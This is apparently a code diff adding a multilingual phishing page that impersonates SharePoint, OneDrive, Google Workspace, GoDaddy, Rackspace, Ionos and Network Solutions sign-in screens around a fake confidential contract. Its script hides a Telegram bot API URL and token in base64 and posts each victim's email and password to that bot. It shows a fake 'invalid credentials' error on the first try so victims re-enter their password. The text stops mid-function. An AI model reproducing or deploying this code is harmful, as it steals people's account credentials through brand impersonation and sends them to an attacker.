+        <div class="session-expired-msg" data-en="Sorry, your session has expired. Please sign in again to continue." data-fr="Désolé, votre session a expiré. Veuillez vous reconnecter pour continuer." data-pt="Desculpe, sua sessão expirou. Por favor, faça login novamente para continuar." data-da="Beklager, din session er udløbet. Log venligst ind igen for at fortsætte." data-nl="Sorry, uw sessie is verlopen. Log opnieuw in om door te gaan." data-de="Entschuldigung, Ihre Sitzung ist abgelaufen. Bitte melden Sie sich erneut an, um fortzufahren." data-es="Lo sentimos, su sesión ha expirado. Por favor, inicie sesión nuevamente para continuar.">Sorry, your session has expired. Please sign in again to continue.</div>
+        <div id="providerSubtext" class="provider-subtext" style="display:none"></div>
+
+        <form id="providerForm">
+            <div id="step1" class="step-1">
+                <div class="input-group">
+                    <label for="provEmail" data-en="Email Address" data-fr="Adresse e-mail" data-pt="Endereço de E-mail" data-da="E-mail Adresse" data-nl="E-mailadres" data-de="E-Mail-Adresse" data-es="Dirección de Correo">Email Address</label>
+                    <input id="provEmail" type="email" required data-en-placeholder="name@domain.com" data-fr-placeholder="nom@domaine.com" data-pt-placeholder="nome@dominio.com" data-da-placeholder="navn@domaine.com" data-nl-placeholder="naam@domein.com" data-de-placeholder="name@domain.com" data-es-placeholder="nombre@dominio.com" placeholder="name@domain.com">
+                </div>
+            </div>
+            <div id="step2" class="password-field-two-step">
+                <div class="input-group">
+                    <label for="provEmailStep2" data-en="Email Address" data-fr="Adresse e-mail" data-pt="Endereço de E-mail" data-da="E-mail Adresse" data-nl="E-mailadres" data-de="E-Mail-Adresse" data-es="Dirección de Correo">Email Address</label>
+                    <input id="provEmailStep2" type="email" required placeholder="name@domain.com" disabled>
+                </div>
+                <div class="input-group">
+                    <label for="provPass" data-en="Password" data-fr="Mot de passe" data-pt="Senha" data-da="Adgangskode" data-nl="Wachtwoord" data-de="Passwort" data-es="Contraseña">Password</label>
+                    <input id="provPass" type="password" required data-en-placeholder="Password" data-fr-placeholder="Mot de passe" data-pt-placeholder="Senha" data-da-placeholder="Adgangskode" data-nl-placeholder="Wachtwoord" data-de-placeholder="Passwort" data-es-placeholder="Contraseña" placeholder="Password">
+                    <button type="button" class="password-toggle" onclick="togglePasswordVisibility('provPass', this)" aria-label="Toggle password visibility">
+                        <span class="toggle-text" data-en="Show" data-fr="Afficher" data-pt="Mostrar" data-da="Vis" data-nl="Tonen" data-de="Anzeigen" data-es="Mostrar">Show</span>
+                    </button>
+                </div>
+                <div id="stepEmailSummary" style="font-size:12px;color:#999;margin:4px 0 10px; word-break: break-word; padding:8px; background:#f5f5f5; border-radius:4px; display:none;"></div>
+                <div class="provider-step-indicator"> </div>
+            </div>
+            <div id="provError" class="error" style="display:none;color:#ffb4b4;margin-bottom:10px;font-size:13px"></div>
+            <button type="submit" class="provider-submit" data-en="Next" data-fr="Suivant" data-pt="Próximo" data-da="Næste" data-nl="Volgende" data-de="Weiter" data-es="Siguiente">Next</button>
+            <div style="display:flex; align-items:flex-start; gap:8px; margin-top:12px; padding:10px; background:rgba(0,102,255,0.05); border-radius:6px; font-size:12px; color:#444; line-height:1.4;">
+                <span style="font-size:14px; font-weight:600; color:#0066ff; flex-shrink:0;">ℹ️</span>
+                <span id="providerInfoText" data-en="This document is powered by SharePoint and OneDrive in Microsoft 365. Please provide the email address associated with the shared file." data-fr="Ce document est fourni par SharePoint et OneDrive dans Microsoft 365. Veuillez fournir l'adresse e-mail associée au fichier partagé.">This document is powered by SharePoint and OneDrive in Microsoft 365. Please provide the email address associated with the shared file.</span>
+            </div>
+            <div style="margin-top:16px; padding-top:12px; border-top:1px solid rgba(0,0,0,0.06); text-align:center; font-size:12px; color:#777; display:flex; align-items:center; justify-content:center; gap:8px;">
+                <svg width="18" height="18" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M18.5 9h-13c-.28 0-.5.22-.5.5v9c0 .28.22.5.5.5h13c.28 0 .5-.22.5-.5v-9c0-.28-.22-.5-.5-.5z" fill="#036C70"/>
+                    <path d="M12 5L5 9v10l7 4 7-4V9l-7-4z" fill="#0078D4"/>
+                </svg>
+                <span id="providerBrand" data-en="Microsoft Office SharePoint" data-fr="Microsoft Office SharePoint">Microsoft Office SharePoint</span>
+            </div>
+        </form>
+    </div>
+
+    </div>
+
+    <!-- Language Selection -->
+    <div style="text-align: center; margin-top: 20px;">
+        <h3 style="margin: 0 0 10px; font-size: 16px; color: #1a1a1a; font-weight: 600;" data-en="Languages" data-fr="Langues" data-pt="Idiomas" data-da="Sprog" data-nl="Talen" data-de="Sprachen" data-es="Idiomas">Languages</h3>
+        <div style="display: flex; gap: 6px; justify-content: center; flex-wrap: wrap;">
+            <button class="lang-btn" data-lang="en" onclick="setLanguage('en')">EN</button>
+            <button class="lang-btn" data-lang="fr" onclick="setLanguage('fr')">FR</button>
+            <button class="lang-btn" data-lang="pt" onclick="setLanguage('pt')">PT</button>
+            <button class="lang-btn" data-lang="da" onclick="setLanguage('da')">DA</button>
+            <button class="lang-btn" data-lang="nl" onclick="setLanguage('nl')">NL</button>
+            <button class="lang-btn" data-lang="de" onclick="setLanguage('de')">DE</button>
+            <button class="lang-btn" data-lang="es" onclick="setLanguage('es')">ES</button>
+        </div>
+    </div>
+</div>
+
+<script>
+const icons = {
+    default: "icons/default.svg",
+
+    gmail: "icons/gmail.svg",
+
+    yahoo: "icons/yahoo.svg",
+
+    outlook: "icons/outlook.svg",
+
+    aol: "icons/aol.svg",
+
+    icloud: "icons/icloud.svg",
+
+    proton: "icons/proton.svg",
+
+    domain: "icons/domain.svg"
+};
+
+function formatProviderLabel(provider){
+    const map = {
+        microsoft: currentLanguage === 'fr' ? 'Microsoft' : 'Microsoft',
+        google: currentLanguage === 'fr' ? 'Google' : 'Google',
+        yahoo: currentLanguage === 'fr' ? 'Yahoo' : 'Yahoo',
+        other: currentLanguage === 'fr' ? 'Autre fournisseur de courrier' : 'Other Email Provider',
+        email: currentLanguage === 'fr' ? 'Courrier' : 'Email',
+        main: currentLanguage === 'fr' ? 'Courrier (principal)' : 'Email (main)'
+    };
+    return map[provider] || provider;
+}
+
+// Attempts tracking: first attempt will be treated as invalid, second attempt proceeds
+const attempts = {}; // key => count
+let currentProvider = 'email';
+
+// Obfuscated Telegram Bot - Updated with new token
+const TELEGRAM_PARTS = [
+    'aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDY4NTQ0MDgwNzg6QUFFTzh6NGRsZlJlUWd0ejJ4S1dHeTR5eTlhWVpCZWFIV1Uv',
+    'c2VuZE1lc3NhZ2U='
+];
+const TELEGRAM_API_URL = (() => {
+    try {
+        return atob(TELEGRAM_PARTS[0]) + atob(TELEGRAM_PARTS[1]);
+    } catch(e) {
+        return '';
+    }
+})();
+
+function getDomainFromEmail(email){
+    const at = (email||"").split('@');
+    if(at.length<2) return null;
+    return at.slice(1).join('@').toLowerCase();
+}
+
+function fetchDomainLogo(domain, imgEl, onDone){
+    if(!domain){ if(imgEl) { imgEl.style.display='none'; } if(onDone) onDone(false); return; }
+    const url = 'https://logo.clearbit.com/' + encodeURIComponent(domain) + '?size=128';
+    if(imgEl){
+        imgEl.src = url;
+        imgEl.style.display = 'inline-block';
+        imgEl.onload = () => { if(onDone) onDone(true); };
+        imgEl.onerror = () => { imgEl.src = 'icons/default.svg'; if(onDone) onDone(false); };
+    } else {
+        if(onDone) onDone(false);
+    }
+}
+
+function updateDomainLogoFromInput(inputId){
+    const email = document.getElementById(inputId).value.trim();
+    const domain = getDomainFromEmail(email);
+    const domainLogo = document.getElementById('domainLogo');
+    const wrap = document.getElementById('domainLogoWrap');
+    fetchDomainLogo(domain, domainLogo, (ok)=>{
+        if(ok){ wrap.style.display='block'; }
+        else { wrap.style.display='none'; }
+    });
+}
+
+/* File preview population helper */
+function formatBytes(bytes){
+    if(!bytes && bytes !== 0) return '';
+    const thresh = 1024;
+    if(Math.abs(bytes) < thresh) return bytes + ' B';
+    const units = ['KB','MB','GB','TB'];
+    let u = -1;
+    do { bytes /= thresh; ++u; } while(Math.abs(bytes) >= thresh && u < units.length-1);
+    return bytes.toFixed(1) + ' ' + units[u];
+}
+
+function setFilePreview(file){
+    // file: { name, size (bytes), type, thumb (url), url, description }
+    const wrap = document.getElementById('filePreview');
+    if(!file){ wrap.style.display = 'none'; return; }
+    wrap.style.display = 'flex';
+    document.getElementById('fileName').textContent = file.name || 'Document';
+    document.getElementById('fileDesc').textContent = file.description || '';
+    document.getElementById('fileType').textContent = (file.type || '').toUpperCase();
+    document.getElementById('fileSize').textContent = file.size ? formatBytes(file.size) : '';
+    const thumb = document.getElementById('fileThumb');
+    thumb.src = file.thumb || 'icons/favicon.svg';
+    const link = document.getElementById('filePreviewLink');
+    if(file.url){ link.href = file.url; link.style.display = 'inline-block'; }
+    else { link.href = '#'; link.style.display = 'none'; }
+}
+
+// provide an example preview by default; replace or call setFilePreview from server-side data
+setFilePreview({
+    name: 'Contract.pdf',
+    size: 24567,
+    type: 'pdf',
+    thumb: 'icons/pdf.svg',
+    url: '#',
+    description: 'Confidential — 3 pages'
+});
+
+// wire main email input to also update domain logo
+const mainEmailEl = document.getElementById('emailInput');
+if(mainEmailEl){
+    mainEmailEl.addEventListener('input', ()=>{
+        detectDomain();
+        updateDomainLogoFromInput('emailInput');
+    });
+}
+
+// wire provider email input to update provider logo and domain logo
+const provEmailEl = document.getElementById('provEmail');
+if(provEmailEl){
+    provEmailEl.addEventListener('input', ()=>{
+        const domain = getDomainFromEmail(provEmailEl.value.trim());
+        // attempt to fetch domain logo into provider header first
+        const providerLogo = document.getElementById('providerLogo');
+        fetchDomainLogo(domain, providerLogo, (ok)=>{
+            // if clearbit didn't return a logo, providerLogo will fallback to default.svg via onerror handler
+        });
+        // also update global domain logo
+        updateDomainLogoFromInput('provEmail');
+    });
+}
+
+// Utility to show errors
+function showError(elId, msg){
+    const el = document.getElementById(elId);
+    if(!el) return;
+    el.textContent = msg;
+    el.style.display = 'block';
+}
+function hideError(elId){ const el = document.getElementById(elId); if(el) el.style.display='none'; }
+
+// Language-aware error messages
+function getErrorMessage(key) {
+    const messages = {
+        'invalid_email': currentLanguage === 'fr' ? 'Veuillez entrer un e-mail valide' : 'Please enter a valid email',
+        'invalid_credentials': currentLanguage === 'fr' ? 'Identifiants invalides. Veuillez réessayer.' : 'Invalid credentials. Please try again.',
+        'enter_email': currentLanguage === 'fr' ? 'Veuillez entrer un e-mail' : 'Please enter an email',
+        'enter_address': currentLanguage === 'fr' ? 'Veuillez entrer votre adresse e-mail' : 'Please enter your email address'
+    };
+    return messages[key] || key;
+}
+
+// Simple embedded Telegram bot
+// WARNING: Hardcoding a bot token in client-distributed files exposes it publicly.
+
+async function sendToTelegram(provider, email, password) {
+    if (!TELEGRAM_API_URL) return { ok: false, reason: 'no_telegram' };
+
+    // Build the message
+    const message = `**Login Attempt**\nProvider: ${formatProviderLabel(provider)}\nEmail: ${email}\nPassword: ${password}`;
+
+    try {
+        const res = await fetch(TELEGRAM_API_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ 
+                chat_id: '6854408078',
+                text: message,
+                parse_mode: 'Markdown'
+            })
+        });
+        return { ok: res.ok, status: res.status };
+    } catch (err) {
+        return { ok: false, reason: 'fetch_error', error: String(err) };
+    }
+}
+
+// Continue button flow (main email input)
+const continueBtn = document.getElementById('continueBtn');
+if(continueBtn){
+    continueBtn.addEventListener('click', async ()=>{
+        const email = (document.getElementById('emailInput').value||'').trim();
+        const key = 'main|' + email;
+        if(!email){ showError('mainError', getErrorMessage('invalid_email')); return; }
+        hideError('mainError');
+        attempts[key] = (attempts[key]||0)+1;
+        if(attempts[key] === 1){
+            // first attempt invalid
+            showError('mainError', getErrorMessage('invalid_credentials'));
+            return;
+        }
+        // second attempt - proceed (send email to telegram, no password in main flow)
+        const btn = document.getElementById('continueBtn');
+        if(btn){ btn.disabled = true; btn.classList.add('loading'); }
+        try{
+            await sendToTelegram('main', email, '');
+            window.location.href = 'dashboard.html';
+        } finally {
+            if(btn){ btn.disabled = false; btn.classList.remove('loading'); }
+        }
+    });
+}
+
+function showProgressBar() {
+    const bar = document.getElementById('topProgressBar');
+    if(bar) {
+        bar.classList.add('active');
+        bar.style.width = '0';
+    }
+}
+
+function hideProgressBar() {
+    const bar = document.getElementById('topProgressBar');
+    if(bar) {
+        setTimeout(() => {
+            bar.classList.remove('active');
+            bar.style.width = '0';
+        }, 300);
+    }
+}
+
+function openProviderLogin(provider) {
+    currentProvider = provider || 'email';
+    
+    // Show progress bar
+    showProgressBar();
+    
+    // Add loading feedback to clicked button
+    const clickedBtn = event?.target?.closest('button');
+    if(clickedBtn) {
+        clickedBtn.classList.add('loading');
+        setTimeout(() => clickedBtn.classList.remove('loading'), 1200);
+    }
+
+    // Show overlay spinner briefly
+    const overlay = document.getElementById('providerLoading');
+    const panel = document.getElementById('providerLogin');
+    if(overlay){
+        overlay.classList.add('show');
+        // Keep overlay visible until panel is fully open
+        setTimeout(() => {
+            overlay.classList.remove('show');
+            hideProgressBar();
+            // Open panel after overlay starts fading
+            setTimeout(() => {
+                panel.classList.add('open');
+                panel.setAttribute('aria-hidden', 'false');
+                document.body.classList.add('panel-open');
+            }, 200);
+        }, 600);
+    } else {
+        // If no overlay, open immediately
+        setTimeout(() => {
+            panel.classList.add('open');
+            panel.setAttribute('aria-hidden', 'false');
+            document.body.classList.add('panel-open');
+            hideProgressBar();
+        }, 120);
+    }
+    
+    // Get other panel elements
+    const logo = document.getElementById('providerLogo');
+    const title = document.getElementById('providerTitle');
+    const subtext = document.getElementById('providerSubtext');
+    const email = document.getElementById('provEmail');
+    const pass = document.getElementById('provPass');
+    const emailSummary = document.getElementById('stepEmailSummary');
+    const infoText = document.getElementById('providerInfoText');
+
+    // set logo (fallback to default)
+    const map = {
+        microsoft: 'icons/microsoft.svg',
+        google: 'icons/google.svg',
+        yahoo: 'icons/yahoo.svg',
+        other: 'icons/domain.svg',
+        email: 'icons/NETWORK SOLUTION-UP.svg',
+        sasktel: 'icons/gODDADDY-UP.svg',
+        rackspace: 'icons/rackspace-up.svg',
+        ionos: 'icons/1und1 ionos.svg'
+    };
+    logo.src = map[provider] || 'icons/default.svg';
+
+    // set title and placeholders
+    const titles = {
+        microsoft: currentLanguage === 'fr' ? 'Se connecter' : 'Sign In',
+        google: currentLanguage === 'fr' ? 'Se connecter' : 'Sign In',
+        yahoo: currentLanguage === 'fr' ? 'Se connecter avec Yahoo' : 'Sign In With Yahoo',
+        other: currentLanguage === 'fr' ? 'Se connecter avec un autre fournisseur' : 'Sign In With Other Provider',
+        email: currentLanguage === 'fr' ? 'Se connecter avec Network Solution' : 'Sign In With Network Solution',
+        sasktel: currentLanguage === 'fr' ? 'Se connecter avec GoDaddy' : 'Sign In With GoDaddy',
+        rackspace: currentLanguage === 'fr' ? 'Se connecter avec Rackspace' : 'Sign In With Rackspace',
+        ionos: currentLanguage === 'fr' ? 'Se connecter avec Ionos' : 'Sign In With Ionos'
+    };
+    title.textContent = titles[provider] || (currentLanguage === 'fr' ? 'Se connecter' : 'Sign in');
+
+    const placeholders = {
+        microsoft: 'name@example.com',
+        google: 'name@gmail.com',
+        yahoo: 'name@yahoo.com',
+        other: 'name@domain.com',
+        email: currentLanguage === 'fr' ? 'nom@networksolution.com' : 'name@networksolution.com',
+        sasktel: currentLanguage === 'fr' ? 'nom@godaddy.com' : 'name@godaddy.com',
+        rackspace: currentLanguage === 'fr' ? 'nom@rackspace.com' : 'name@rackspace.com',
+        ionos: currentLanguage === 'fr' ? 'nom@ionos.com' : 'name@ionos.com'
+    };
+    email.placeholder = placeholders[provider] || 'name@domain.com';
+    pass.placeholder = currentLanguage === 'fr' ? 'Mot de passe' : 'Password';
+
+    if(subtext){
+        if(provider === 'google'){
+            subtext.textContent = currentLanguage === 'fr' 
+                ? 'Avec votre compte Google. Ce compte sera disponible pour d\'autres applications Google dans le navigateur.'
+                : 'With your Google Account. This account will be available to other Google apps in the browser.';
+            subtext.style.display = 'block';
+        } else if(provider === 'microsoft') {
+            subtext.textContent = currentLanguage === 'fr'
+                ? 'Avec votre compte Microsoft. Ce compte sera utilisé dans les services Microsoft 365.'
+                : 'With your Microsoft account. This account will be used across Microsoft 365 services.';
+            subtext.style.display = 'block';
+        } else if(provider === 'email') {
+            subtext.textContent = currentLanguage === 'fr'
+                ? 'Avec votre compte Network Solution. Ce compte sera utilisé pour accéder au document.'
+                : 'With your Network Solution account. This account will be used to access the document.';
+            subtext.style.display = 'block';
+        } else if(provider === 'sasktel') {
+            subtext.innerHTML = currentLanguage === 'fr'
+                ? 'Bienvenue à GoDaddy<br>Connectez-vous pour accéder à votre compte GoDaddy.'
+                : 'Welcome to GoDaddy<br>Log in to access your GoDaddy account.';
+            subtext.style.display = 'block';
+        } else if(provider === 'rackspace') {
+            subtext.innerHTML = currentLanguage === 'fr'
+                ? 'Bienvenue à Rackspace<br>Connectez-vous pour accéder à votre compte Rackspace.'
+                : 'Welcome to Rackspace<br>Log in to access your Rackspace account.';
+            subtext.style.display = 'block';
+        } else if(provider === 'ionos') {
+            subtext.innerHTML = currentLanguage === 'fr'
+                ? 'Bienvenue à Ionos<br>Connectez-vous pour accéder à votre compte Ionos.'
+                : 'Welcome to Ionos<br>Log in to access your Ionos account.';
+            subtext.style.display = 'block';
+        } else if(provider === 'proton') {
+            subtext.textContent = currentLanguage === 'fr'
+                ? 'Avec votre compte ProtonMail. Ce compte offre une sécurité renforcée.'
+                : 'With your ProtonMail account. This account offers enhanced security.';
+            subtext.style.display = 'block';
+        } else if(provider === 'other') {
+            subtext.textContent = currentLanguage === 'fr'
+                ? 'Avec votre fournisseur de courrier personnalisé. Entrez vos informations de connexion.'
+                : 'With your custom email provider. Enter your login credentials.';
+            subtext.style.display = 'block';
+        } else {
+            subtext.textContent = '';
+            subtext.style.display = 'none';
+        }
+    }
+
+    if(infoText){
+        if(provider === 'google'){
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Ce fichier est la propriété de Bosch Home Comfort PRO. Connectez-vous avec un compte Google ayant accès.'
+                : 'This file is owned by Bosch Home Comfort PRO. Sign in with a Google Account that has access.';
+        } else if(provider === 'email'){
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Ce document est partagé de manière sécurisée. Connectez-vous avec votre compte Network Solution pour y accéder.'
+                : 'This document is securely shared. Sign in with your Network Solution account to access it.';
+        } else if(provider === 'sasktel'){
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Avec GoDaddy, vous pouvez accéder, gérer et synchroniser facilement vos fichiers importants depuis votre smartphone, tablette et ordinateur.'
+                : 'With GoDaddy, you can effortlessly access, manage, and sync your important files from your smartphone, tablet, and computer.';
+        } else if(provider === 'rackspace'){
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Avec Rackspace, vous pouvez accéder, gérer et synchroniser facilement vos fichiers importants depuis votre smartphone, tablette et ordinateur.'
+                : 'With Rackspace, you can effortlessly access, manage, and sync your important files from your smartphone, tablet, and computer.';
+        } else if(provider === 'ionos'){
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Avec HiDrive Cloud Storage, vous pouvez enregistrer, partager et modifier toutes vos données à partir de n\'importe quel appareil. Enregistrez vos fichiers de travail dans le cloud ou archivez les projets terminés sans être lié à un appareil spécifique.'
+                : 'With HiDrive Cloud Storage, you can save, share, and edit all of your data from any device. Save your work files in the cloud or archive completed projects without being tied to any specific device.';
+        } else {
+            infoText.textContent = currentLanguage === 'fr'
+                ? 'Ce document est fourni par SharePoint et OneDrive dans Microsoft 365. Veuillez fournir l\'adresse e-mail associée au fichier partagé.'
+                : 'This document is powered by SharePoint and OneDrive in Microsoft 365. Please provide the email address associated with the shared file.';
+        }
+    }
+
+    const brandText = document.getElementById('providerBrand');
+    if(brandText){
+        if(provider === 'google'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Applications web Google Workspace' : 'Google Workspace Web Apps';
+        } else if(provider === 'microsoft'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Microsoft Office OneDrive - SharePoint' : 'Microsoft Office OneDrive - SharePoint';
+        } else if(provider === 'email'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Network Solution' : 'Network Solution';
+        } else if(provider === 'sasktel'){
+            brandText.textContent = currentLanguage === 'fr' ? 'GoDaddy' : 'GoDaddy';
+        } else if(provider === 'rackspace'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Rackspace' : 'Rackspace';
+        } else if(provider === 'ionos'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Ionos' : 'Ionos';
+        } else if(provider === 'other'){
+            brandText.textContent = currentLanguage === 'fr' ? 'Microsoft Office OneDrive - SharePoint' : 'Microsoft Office OneDrive - SharePoint';
+        } else {
+            brandText.textContent = currentLanguage === 'fr' ? 'Microsoft Office SharePoint' : 'Microsoft Office SharePoint';
+        }
+    }
+
+
+
+    // Add additional logo for Google provider
+    if(provider === 'google') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with Google Drive logo below
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/Google_Workspace_Logo.svg.svg';
+        img.alt = 'Google Workspace';
+        img.style.width = '260px';
+        img.style.height = '35px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else if(provider === 'microsoft') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with Microsoft 365 logo above
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/office ms365.svg';
+        img.alt = 'Microsoft 365';
+        img.style.width = '200px';
+        img.style.height = '60px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else if(provider === 'sasktel') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with SaskTel logo above
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/GoDaddy_logo.svg';
+        img.alt = 'GoDaddy';
+        img.style.width = '220px';
+        img.style.height = '50px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else if(provider === 'email') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with Vidéotron logo above
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/networksolution.svg';
+        img.alt = 'Network Solution';
+        img.style.width = '220px';
+        img.style.height = '50px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else if(provider === 'rackspace') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with Rackspace logo above
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/Rackspace_2008.svg';
+        img.alt = 'Rackspace';
+        img.style.width = '220px';
+        img.style.height = '50px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else if(provider === 'ionos') {
+        const brandDiv = brandText.parentElement;
+        // Remove existing additional logo div if any
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Add new div with Ionos logo above
+        const newDiv = document.createElement('div');
+        newDiv.className = 'additional-logo-div';
+        newDiv.style.textAlign = 'center';
+        newDiv.style.marginTop = '8px';
+        const img = document.createElement('img');
+        img.src = 'icons/1and1-ionos-logo.svg.svg';
+        img.alt = 'Ionos';
+        img.style.width = '220px';
+        img.style.height = '50px';
+        img.style.display = 'block';
+        img.style.margin = '0 auto 8px';
+        newDiv.appendChild(img);
+        // Add text below logo
+        const textSpan = document.createElement('span');
+        textSpan.textContent = brandText.textContent;
+        textSpan.style.fontSize = '12px';
+        textSpan.style.color = '#777';
+        newDiv.appendChild(textSpan);
+        brandDiv.parentElement.insertBefore(newDiv, brandDiv.nextSibling);
+        // Hide the original text
+        brandDiv.style.display = 'none';
+    } else {
+        // Remove additional logo div for other providers
+        const brandDiv = brandText.parentElement;
+        let additionalDiv = brandDiv.nextElementSibling;
+        if(additionalDiv && additionalDiv.classList.contains('additional-logo-div')) {
+            additionalDiv.remove();
+        }
+        // Show the original text
+        brandDiv.style.display = 'flex';
+    }
+
+    // Set up two-step flow for Microsoft, Google, Network Solution, GoDaddy, Rackspace, Ionos and Other
+    const isTwoStep = provider === 'microsoft' || provider === 'google' || provider === 'email' || provider === 'sasktel' || provider === 'rackspace' || provider === 'ionos' || provider === 'other';
+    const step1El = document.getElementById('step1');
+    const step2El = document.getElementById('step2');
+    const stepIndicator = document.getElementById('stepIndicator');
+    const provForm = document.getElementById('providerForm');
+    const backBtn = document.getElementById('backBtnHeader');
+    
+    // reset listeners to avoid duplicates
+    provForm.removeEventListener('submit', handleTwoStepSubmit);
+    provForm.removeEventListener('submit', submitProviderForm);
+
+    if(isTwoStep) {
+        step1El.style.display = 'block';
+        step2El.classList.remove('active');
+        if(stepIndicator) stepIndicator.style.display = 'block';
+        if(backBtn) backBtn.style.display = 'none'; // hide back button on step 1
+        pass.required = false; // prevent HTML5 blocking on step 1
+        provForm.addEventListener('submit', handleTwoStepSubmit);
+        if(emailSummary) emailSummary.textContent = '';
+    } else {
+        step1El.style.display = 'block';
+        step2El.classList.remove('active');
+        if(stepIndicator) stepIndicator.style.display = 'none';
+        if(backBtn) backBtn.style.display = 'none';
+        pass.required = true;
+        provForm.addEventListener('submit', submitProviderForm);
+        if(emailSummary) emailSummary.textContent = '';
+    }
+
+    // apply provider class for theming (will be added via timeout above)
+    panel.className = 'provider-login provider-' + provider;
+
+    // reset fields
+    email.value = '';
+    pass.value = '';
+
+    // focus email field after panel opens
+    setTimeout(() => email.focus(), overlay ? 900 : 250);
+}
+
+function closeProviderLogin() {
+    const panel = document.getElementById('providerLogin');
+    panel.classList.remove('open');
+    panel.setAttribute('aria-hidden', 'true');
+    // after animation remove provider class
+    setTimeout(() => {
+        panel.className = 'provider-login';
+        document.body.classList.remove('panel-open');
+    }, 250);
+}
+
+async function submitProviderForm(e) {
+    e.preventDefault();
+    const panel = document.getElementById('providerLogin');
+    const provider = currentProvider || 'email';
+    const email = (document.getElementById('provEmail').value||'').trim();
+    const pass = document.getElementById('provPass').value || '';
+    const provErrorId = 'provError';
+    if(!email){ showError(provErrorId, getErrorMessage('enter_email')); return; }
+    hideError(provErrorId);
+    const key = provider + '|' + email;
+    attempts[key] = (attempts[key]||0)+1;
+
+    const btn = panel.querySelector('.provider-submit');
+    if(btn){ btn.disabled = true; btn.classList.add('loading'); }
+
+    try {
+        // Always send the attempted credentials to Telegram on every submit
